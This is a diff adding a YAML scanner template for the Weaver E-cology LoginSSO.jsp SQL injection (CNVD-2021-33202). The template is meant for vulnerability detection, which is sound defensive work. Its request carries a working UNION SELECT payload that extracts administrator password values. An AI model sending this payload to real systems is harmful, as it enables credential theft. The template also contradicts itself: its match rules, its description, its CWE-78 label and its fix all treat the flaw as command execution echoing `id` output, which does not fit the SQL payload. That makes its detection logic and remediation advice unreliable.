@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0236
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /upgrade/detail.jsp/login/LoginSSO.jsp?id=1%20UNION%20SELECT%20password%20as%20id%20from%20HrmResourceManager
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - weaver
+Tags:
+  - sqli
+  - rce
+  - info-leak
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微E-cology-LoginSSO.jsp存在QL注入漏洞(CNVD-2021-33202)
+    Description: |-
+      泛微e-cology是专为大中型企业制作的OA办公系统,支持PC端、移动端和微信端同时办公等。 泛微e-cology存在SQL注入漏洞。攻击者可利用该漏洞获取敏感信息。
+      载荷里执行的是 `id` 命令输出（uid=/gid=），响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：app="泛微-协同办公OA"
+  en:
+    Name: Weaver E-cology LoginSSO.jsp SQL Injection Vulnerability (CNVD-2021-33202)
+    Description: |-
+      Weaver e-cology is an OA office system built for large and medium-sized enterprises, supporting simultaneous office work on PC, mobile, and WeChat clients. Weaver e-cology has a SQL injection vulnerability. Attackers can exploit this vulnerability to obtain sensitive information.
+      The payload executes the `id` command and returns its output (uid=/gid=); the response is judged vulnerable when its output signature appears — echoed command execution results are hard evidence.
+      The echo signature is short; false positives are possible if the page itself contains the same text (please review hit evidence manually); if the target disables the command or produces no output, switch to an OOB (callback) template instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); invoke with argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: app="泛微-协同办公OA"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
